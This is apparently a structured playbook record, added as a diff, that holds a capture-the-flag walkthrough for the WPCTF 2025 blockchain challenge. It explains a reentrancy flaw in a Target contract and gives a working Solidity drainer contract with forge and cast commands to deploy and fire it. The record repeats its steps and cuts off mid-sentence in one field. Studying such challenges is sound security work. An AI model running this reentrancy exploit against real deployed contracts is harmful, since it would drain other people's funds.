@@ -1,0 +1,190 @@
+{
+  "id": "wuerthphoenix-wpctf2025-d5400739c913",
+  "technique_id": "TECH-28E1FDE80897C066",
+  "name": "Blockchain (by @g4B and @mc giangi)",
+  "category": "misc",
+  "schema_category": "misc",
+  "subcategory": "blockchain",
+  "platform": "Wpctf 2025",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Node.js"
+  ],
+  "description": "The challenge provides two instances. A RPC endpoint to a local geth node with the Setup and Target contracts deployed, and a netcat connection to interact with the challenge script. The goal is to drain the Target contract. Success is measured by the Setup contract's isSolved() function, which will return true once the Target's balance is zero.",
+  "concept": "Let's examine the Target.sol contract. At first glance, we see the developer is aware of reentrancy attacks. The withdraw function is correctly secured with a noReentrant modifier, which follows the Checks-Effects-Interactions pattern (by using a mutex). However, the giveMeAReward function, which also transfers Ether, does not use this modifier. More importantly, it violates the Checks-Effects-Interactions pattern: Check: It calls notSoFast(), which checks the lastAction timestamp. Interaction: It performs the external call: user.<REDACTED_FLAG>(\"\"). Effect: Only after the external call, it updates the state: lastAction[msg.sender] = block.timestamp;. Because the state update happens aft",
+  "objective": "Reproduce the documented solution for Blockchain (by @g4B and @mc giangi) and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "3. Exploitation Strategy",
+    "4. Execution",
+    "4. Execution (command 2)"
+  ],
+  "flag_method": {
+    "method": "After the transaction succeeds, the Target contract is empty. We can now interact with the challenge script to get the flag.",
+    "location": "5. Get the Flag",
+    "format": "call{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "WuerthPhoenix/wpctf2025",
+    "url": "https://github.com/WuerthPhoenix/wpctf2025/blob/8dfbc16c6dcc43976fcd225208d5e466def5781a/challenges/misc/medium/blockchain/walkthrough.md",
+    "author": "WuerthPhoenix",
+    "license": "not stated",
+    "path": "challenges/misc/medium/blockchain/walkthrough.md",
+    "commit": "8dfbc16c6dcc43976fcd225208d5e466def5781a",
+    "retrieved_at": "2026-11-27T12:51:44.438278+00:00",
+    "content_sha256": "8ad780bfec7d30865b4ab20eaa5fd7101ece1401b77aea445fbded38ad7b8b16",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "e04d90283caf6c091e35c55a94624e2a16ecc70ee4ad5135bc07daee2394c693",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 2,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/WuerthPhoenix/wpctf2025/blob/8dfbc16c6dcc43976fcd225208d5e466def5781a/challenges/misc/medium/blockchain/walkthrough.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/WuerthPhoenix/wpctf2025/blob/8dfbc16c6dcc43976fcd225208d5e466def5781a/challenges/misc/medium/blockchain/walkthrough.md"
+  ],
+  "source_repository": "WuerthPhoenix/wpctf2025",
+  "author": "WuerthPhoenix",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 2/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T12:51:44.438319+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Blockchain (by @g4B and @mc giangi)",
+      "general",
+      "Wpctf 2025"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "3-exploitation-strategy",
+      "phase": "exploitation",
+      "title": "3. Exploitation Strategy",
+      "action": "Our attack plan is as follows: 1. Create an Exploit contract that will recursively call giveMeAReward. 2. The Exploit contract's receive() function will be the attack vector. 3. The loop will be: Exploit calls attack(). attack() calls Target.giveMeAReward(). Target sends 1 ETH to Exploit, triggering Exploit.receive(). Exploit.receive() calls Target.giveMeAReward() again. This loop repeats until the Target's balance is less than 1 ETH. 4. The Target starts with 100 ETH, so this loop will run 100\n\nDocumented artifact:\n// SPDX-License-Identifier: MIT\npragma solidity 0.8.30;\n\ninterface TargetVault {\n    function giveMeAReward(address users) external;\n}\n\ncontract Exploit {\n    TargetVault public target;\n    address public justmyself;\n\n    constructor(address _vault) payable {\n        target = TargetVault(_vault);\n        justmyself = payable(address(this));\n    }\n\n    function attack() public payable {\n        target.giveMeAReward(justmyself);\n    }\n\n    receive() external payable {\n        if (address(target).balance >= 1 ether) {\n            target.giveMeAReward(justmyself);\n        }\n    }\n}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "solidity",
+      "tool": "",
+      "expected": "",
+      "next_step": "4. Execution",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-execution",
+      "phase": "analysis",
+      "title": "4. Execution",
+      "action": "First, we deploy the Exploit contract, passing the Target's address to its constructor. This will give us the deployed address, which we'll call $ATTACKER_CONTRACT. Next, we launch the attack. A simple cast send will fail due to gas estimation errors or client-side fee caps. The 100-deep recursive call is too complex to estimate, and the potential fee (Gas Limit \\* Gas Price) will exceed cast's default safety cap. To succeed, we must manually override the gas limit parameter: gas-limit 700000000",
+      "purpose": "",
+      "precondition": "",
+      "command": "forge create Attacker.sol:Exploit \\\n    --rpc-url $RPC_URL \\\n    --private-key $PRIVATE_KEY \\\n    --broadcast \\\n    --constructor-args $TARGET",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-execution-command-2",
+      "phase": "analysis",
+      "title": "4. Execution (command 2)",
+      "action": "First, we deploy the Exploit contract, passing the Target's address to its constructor. This will give us the deployed address, which we'll call $ATTACKER_CONTRACT. Next, we launch the attack. A simple cast send will fail due to gas estimation errors or client-side fee caps. The 100-deep recursive call is too complex to estimate, and the potential fee (Gas Limit \\* Gas Price) will exceed cast's default safety cap. To succeed, we must manually override the gas limit parameter: gas-limit 700000000",
+      "purpose": "",
+      "precondition": "",
+      "command": "cast send $ATTACKER_CONTRACT \"attack()\" \\\n    --rpc-url $RPC_URL \\\n    --private-key $PRIVATE_KEY \\\n    --gas-limit 700000000",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "3-exploitation-strategy",
+      "phase": "exploitation",
+      "title": "3. Exploitation Strategy",
+      "action": "Our attack plan is as follows: 1. Create an Exploit contract that will recursively call giveMeAReward. 2. The Exploit contract's receive() function will be the attack vector. 3. The loop will be: Exploit calls attack(). attack() calls Target.giveMeAReward(). Target sends 1 ETH to Exploit, triggering Exploit.receive(). Exploit.receive() calls Target.giveMeAReward() again. This loop repeats until the Target's balance is less than 1 ETH. 4. The Target starts with 100 ETH, so this loop will run 100\n\nDocumented artifact:\n// SPDX-License-Identifier: MIT\npragma solidity 0.8.30;\n\ninterface TargetVault {\n    function giveMeAReward(address users) external;\n}\n\ncontract Exploit {\n    TargetVault public target;\n    address public justmyself;\n\n    constructor(address _vault) payable {\n        target = TargetVault(_vault);\n        justmyself = payable(address(this));\n    }\n\n    function attack() public payable {\n        target.giveMeAReward(justmyself);\n    }\n\n    receive() external payable {\n        if (address(target).balance >= 1 ether) {\n            target.giveMeAReward(justmyself);\n        }\n    }\n}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "solidity",
+      "tool": "",
+      "expected": "",
+      "next_step": "4. Execution",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-execution",
+      "phase": "analysis",
+      "title": "4. Execution",
+      "action": "First, we deploy the Exploit contract, passing the Target's address to its constructor. This will give us the deployed address, which we'll call $ATTACKER_CONTRACT. Next, we launch the attack. A simple cast send will fail due to gas estimation errors or client-side fee caps. The 100-deep recursive call is too complex to estimate, and the potential fee (Gas Limit \\* Gas Price) will exceed cast's default safety cap. To succeed, we must manually override the gas limit parameter: gas-limit 700000000",
+      "purpose": "",
+      "precondition": "",
+      "command": "forge create Attacker.sol:Exploit \\\n    --rpc-url $RPC_URL \\\n    --private-key $PRIVATE_KEY \\\n    --broadcast \\\n    --constructor-args $TARGET",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-execution-command-2",
+      "phase": "analysis",
+      "title": "4. Execution (command 2)",
+      "action": "First, we deploy the Exploit contract, passing the Target's address to its constructor. This will give us the deployed address, which we'll call $ATTACKER_CONTRACT. Next, we launch the attack. A simple cast send will fail due to gas estimation errors or client-side fee caps. The 100-deep recursive call is too complex to estimate, and the potential fee (Gas Limit \\* Gas Price) will exceed cast's default safety cap. To succeed, we must manually override the gas limit parameter: gas-limit 700000000",
+      "purpose": "",
+      "precondition": "",
+      "command": "cast send $ATTACKER_CONTRACT \"attack()\" \\\n    --rpc-url $RPC_URL \\\n    --private-key $PRIVATE_KEY \\\n    --gas-limit 700000000",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "netcat"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T12:51:46.076668+00:00",
+  "updated_at": "2026-11-29T12:11:22+00:00"
+}
